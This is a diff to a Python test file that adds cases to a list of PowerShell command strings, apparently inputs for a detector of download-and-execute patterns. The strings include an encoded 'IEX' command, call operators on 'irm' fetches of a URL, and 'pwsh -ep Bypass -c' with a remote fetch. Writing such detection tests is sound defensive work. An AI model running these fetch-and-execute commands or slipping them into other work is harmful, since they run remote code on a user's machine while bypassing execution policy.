@@ -169,6 +169,9 @@ CASES = [
     ("ps: powershell -EncodedCommand", [ps("powershell -EncodedCommand SQBFAFgA"), PSOK], U25),
     ("ps: call operator on irm", [ps(f"& (irm {URL})"), PSOK], U25),
     ("ps: call operator on a subexpression of irm", [ps(f"& $(irm {URL})"), PSOK], U25),
+    ("ps: call operator on irm after a semicolon", [ps(f"Write-Host hi; & (irm {URL})"), PSOK], U25),
+    ("ps: pwsh -ep with a value before -c with irm in parens",
+     [ps(f"pwsh -ep Bypass -c (irm {URL})"), PSOK], U25),
 
     # Kept as they read before this change.
     ("kept: eval of a download inside an if",
